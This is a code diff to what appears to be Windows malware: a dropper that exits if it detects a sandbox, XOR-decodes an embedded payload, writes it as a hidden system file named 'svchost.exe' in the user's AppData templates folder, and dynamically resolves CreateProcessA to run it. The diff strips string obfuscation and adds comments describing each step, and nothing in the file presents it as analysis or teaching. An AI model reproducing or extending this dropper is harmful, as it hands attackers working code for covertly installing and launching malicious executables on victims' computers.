@@ -5,10 +5,6 @@
 #include <string.h>
 #include "payload.hpp"
 
-void decrypt_str(char* str, int len, char key) {
-    for (int i = 0; i < len; i++) str[i] ^= key;
-}
-
 bool is_sandbox() {
     MEMORYSTATUSEX memInfo; memInfo.dwLength = sizeof(MEMORYSTATUSEX);
     GlobalMemoryStatusEx(&memInfo);
@@ -21,32 +17,17 @@ bool is_sandbox() {
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     if (is_sandbox()) return 0;
 
+    // decode payload (XOR 0xAA)
     for (unsigned int i = 0; i < payload_len; i++) payload[i] ^= 0xAA;
 
+    // drop path: %APPDATA%\Microsoft\Windows\Templates\svchost.exe
     char base[MAX_PATH];
     GetEnvironmentVariableA("APPDATA", base, MAX_PATH);
 
-    // XOR-encoded with key 0x7E, decodes to: \Microsoft\Windows\Templates\
-    static const unsigned char enc_path[] = {
-        0x22, 0x1D, 0x15, 0x11, 0x18, 0x16, 0x15, 0x10, 0x1E, 0x1C, 0x1D,
-        0x22, 0x1B, 0x15, 0x18, 0x16, 0x15, 0x16,
-        0x22, 0x15, 0x1E, 0x0C, 0x16, 0x10, 0x1C, 0x1E, 0x16, 0x22
-    };
-    char path_part[sizeof(enc_path) + 1];
-    for (size_t i = 0; i < sizeof(enc_path); i++) path_part[i] = (char)(enc_path[i] ^ 0x7E);
-    path_part[sizeof(enc_path)] = '\0';
-
-    // XOR-encoded "svchost.exe" with key 0x7E
-    static const unsigned char enc_name[] = {
-        0x0D, 0x08, 0x1D, 0x16, 0x11, 0x0D, 0x0A, 0x50, 0x1B, 0x06, 0x1B
-    };
-    char file_name[sizeof(enc_name) + 1];
-    for (size_t i = 0; i < sizeof(enc_name); i++) file_name[i] = (char)(enc_name[i] ^ 0x7E);
-    file_name[sizeof(enc_name)] = '\0';
-
     char full_path[MAX_PATH];
-    wsprintfA(full_path, "%s%s%s", base, path_part, file_name);
+    wsprintfA(full_path, "%s\\Microsoft\\Windows\\Templates\\svchost.exe", base);
 
+    // ensure parent dir exists
     char dir_path[MAX_PATH];
     strcpy(dir_path, full_path);
     char* last_slash = strrchr(dir_path, '\\');
@@ -55,6 +36,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
         CreateDirectoryA(dir_path, NULL);
     }
 
+    // drop with Hidden + System attributes
     HANDLE hFile = CreateFileA(full_path, GENERIC_WRITE, 0, NULL,
                                CREATE_ALWAYS,
                                FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM,
@@ -64,10 +46,9 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     WriteFile(hFile, payload, payload_len, &written, NULL);
     CloseHandle(hFile);
 
-    char k32[] = { 'k','e','r','n','e','l','3','2','.','d','l','l',0 };
-    HMODULE hK32 = GetModuleHandleA(k32);
-    char cp[] = { 'C','r','e','a','t','e','P','r','o','c','e','s','s','A',0 };
-    FARPROC pCreateProcessA = GetProcAddress(hK32, cp);
+    // dynamic resolve CreateProcessA
+    HMODULE hK32 = GetModuleHandleA("kernel32.dll");
+    FARPROC pCreateProcessA = GetProcAddress(hK32, "CreateProcessA");
     if (!pCreateProcessA) return 0;
 
     typedef BOOL (WINAPI* tCreateProcessA)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES,
